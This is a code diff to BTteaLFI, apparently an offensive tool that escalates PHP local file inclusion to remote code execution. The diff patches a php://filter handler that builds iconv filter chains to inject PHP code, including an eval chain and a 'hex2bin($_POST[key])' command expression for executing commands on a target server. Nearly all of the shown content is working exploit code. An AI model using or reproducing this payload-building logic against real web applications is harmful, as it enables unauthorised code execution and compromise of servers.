@@ -1,5 +1,5 @@
 # BTteaLFI
-# Copyright (C) 2024-2025 BTtea
+# Copyright (C) 2024-2027 BTtea
 #
 # This file is licensed under GPLv2. See LICENSE.txt for details.
 
@@ -90,8 +90,8 @@ class PhpFilterHandler(BaseRceHandler):
         """Test if php://filter content gets PHP-parsed."""
         from lib.php_wrapper import build_iconv_chain
 
-        exec_marker = random_string()
-        php_code = f'<?php echo "{exec_marker}";; //'
+        exec_marker = str(random.randint(1000000, 9999999))
+        php_code = f'<?php echo {exec_marker};;  //'
         assert len(php_code) == 24
 
         try:
@@ -122,7 +122,7 @@ class PhpFilterHandler(BaseRceHandler):
         from lib.php_wrapper import build_iconv_chain
 
         for _ in range(900):
-            key = random.randint(100, 999)
+            key = random.randint(100000, 999999)
             for pad in range(20):
                 sp = ' ' * pad
                 php_code = (
@@ -139,7 +139,7 @@ class PhpFilterHandler(BaseRceHandler):
                 self._eval_key = str(key)
                 cmd_key = key
                 while cmd_key == key:
-                    cmd_key = random.randint(100, 999)
+                    cmd_key = random.randint(100000, 999999)
                 self._cmd_key = str(cmd_key)
                 self.logger.debug(
                     f'eval chain built (eval_key={key}, '
@@ -158,8 +158,8 @@ class PhpFilterHandler(BaseRceHandler):
         """
         from urllib.parse import quote
 
-        pre = self._chr_expr(self.prefix_marker)
-        suf = self._chr_expr(self.suffix_marker)
+        pre = self._php_chr(self.prefix_marker)
+        suf = self._php_chr(self.suffix_marker)
         k = self._cmd_key
 
         cmd_expr = f'hex2bin($_POST[{k}])'
@@ -206,7 +206,3 @@ class PhpFilterHandler(BaseRceHandler):
             return None
         return self._extract_output(resp.body)
 
-    @staticmethod
-    def _chr_expr(s):
-        """Convert string to PHP chr() concatenation (quote-free)."""
-        return '.'.join(f'chr({ord(c)})' for c in s)
